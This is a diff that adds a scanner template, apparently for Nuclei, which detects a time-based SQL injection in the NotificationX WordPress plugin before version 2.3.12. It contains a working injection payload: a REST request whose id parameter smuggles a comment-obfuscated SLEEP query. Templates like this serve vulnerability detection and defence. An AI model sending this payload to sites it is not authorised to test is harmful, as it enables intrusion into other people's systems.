@@ -1,0 +1,40 @@
+id: notificationx-sqli
+info:
+  name: NotificationX < 2.3.12 - SQL Injection
+  severity: high
+  tags:
+  - time-based-sqli
+  - wpscan
+  - sqli
+  - wp
+  - wp-plugin
+  - wordpress
+  - notificationx-sql-injection
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-json/ HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - '@timeout: 10s
+
+    GET /wp-json/notificationx/v1/notification/1?api_key={{md5(''{{apikey}}'')}}&id[1]=%3d(SELECT/**/1/**/WHERE/**/SLEEP(6))
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=6
+    - status_code == 401
+    - contains(content_type, "application/json")
+    - contains(body, "There is no notification created with this id")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
